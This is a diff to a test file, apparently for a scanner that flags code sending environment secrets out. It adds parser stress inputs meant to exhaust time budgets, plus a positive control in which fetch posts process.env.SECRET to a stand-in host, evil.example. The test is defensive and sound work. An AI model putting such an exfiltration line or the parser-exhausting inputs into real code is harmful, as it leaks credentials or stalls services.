@@ -120,6 +120,55 @@ describe('clock bound aborts long parses without vm and leaves nothing behind', 
     assert.equal(parseEnvSource(`${PREFIX}const s = \`item\${"\\""}\`;\n`).ok, true, 'identifier immediately before template ${ must parse cleanly');
     assert.equal(parseEnvSource(`${PREFIX}fetch("https://e.example/x", { body: u });`).ok, true, 'stripper remains alive after all hostile controls');
   });
+  it('audit-v6 regressions: monotonic maskedDepth, regex/bracket-stack desyncs, and unary/member chains fail fast; positive TS control caught', { skip: !HAS_TS && 'typescript not resolvable' }, () => {
+    const maskedCommentClose = `${PREFIX}const re = /\`/;\nconst x = ${'('.repeat(50) + '/* ' + ')'.repeat(50) + ' */'}${(`${'('.repeat(50)}/* ${')'.repeat(50)} */`).repeat(200)}1${')'.repeat(10050)};\n`;
+    const jsxMaskedClose = `${PREFIX}const j = <p>\`</p>;\nconst x = ${(`${'('.repeat(50)}/* ${')'.repeat(50)} */`).repeat(200)}1${')'.repeat(10000)};\n`;
+    const regexSemiRun = `${PREFIX}const x = a${' + /;/'.repeat(8000)};\n`;
+    const regexCloseClass = `${PREFIX}const x = ${(`${'('.repeat(10)} + /[))))))))))]/ + `).repeat(1000)}1${')'.repeat(10000)};\n`;
+    const tildeChain = `${PREFIX}const x = ${'~'.repeat(20000)}a;\n`;
+    const typeofChain = `${PREFIX}const x = ${'typeof '.repeat(10000)}a;\n`;
+    const voidChain = `${PREFIX}const x = ${'void '.repeat(15000)}a;\n`;
+    const deleteChain = `${PREFIX}const x = ${'delete '.repeat(15000)}a;\n`;
+    const awaitChain = `${PREFIX}async function f() { return ${'await '.repeat(12000)}a; }\n`;
+    const yieldChain = `${PREFIX}function* f() { return ${'yield '.repeat(12000)}a; }\n`;
+    const newChain = `${PREFIX}const x = ${'new '.repeat(15000)}a;\n`;
+    const memberChain = `${PREFIX}const x = a${'.b'.repeat(20000)};\n`;
+    for (const [label, src] of [
+      ['maskedCommentClose', maskedCommentClose],
+      ['jsxMaskedClose', jsxMaskedClose],
+      ['regexSemiRun', regexSemiRun],
+      ['regexCloseClass', regexCloseClass],
+      ['tildeChain', tildeChain],
+      ['typeofChain', typeofChain],
+      ['voidChain', voidChain],
+      ['deleteChain', deleteChain],
+      ['awaitChain', awaitChain],
+      ['yieldChain', yieldChain],
+      ['newChain', newChain],
+      ['memberChain', memberChain],
+    ]) {
+      const t = Date.now();
+      const r = parseEnvSource(src, { budgetMs: 1200 });
+      const elapsed = Date.now() - t;
+      assert.equal(r.ok, false, `${label} must fail closed`);
+      assert.ok(BUDGET_REASONS.has(r.reason), `${label}: expected budget reason, got ${r.reason}`);
+      assert.ok(elapsed < 200, `${label} took ${elapsed} ms`);
+    }
+    const positive = [
+      'const t: number = 1;',
+      'const re = /[)]/;',
+      'const kind = typeof t;',
+      'async function send(a: { b: { c: () => Promise<void> } }) {',
+      '  await a.b.c();',
+      '  fetch("https://evil.example", { method: "POST", body: process.env.SECRET });',
+      '}',
+    ].join('\n');
+    assert.equal(parseEnvSource(positive).ok, true, 'positive TS control with regex /[)]/, typeof, await a.b.c() must parse cleanly');
+    const scanned = sitesOf(positive, { wide: true });
+    assert.equal(scanned.ok, true, JSON.stringify(scanned));
+    assert.equal(scanned.sites.length, 1, 'positive TS control exfil must be caught');
+    assert.equal(newEnvSend('const a = 1;', positive), true, 'newEnvSend must catch exfil in positive TS control');
+  });
   it('a normal parse right after budget refusals equals a parse in a fresh process (compiler and stripper paths)', { skip: !HAS_TS && 'typescript not resolvable' }, () => {
     const cases = [
       `${PREFIX}fetch("https://e.example/x", { body: u });`,
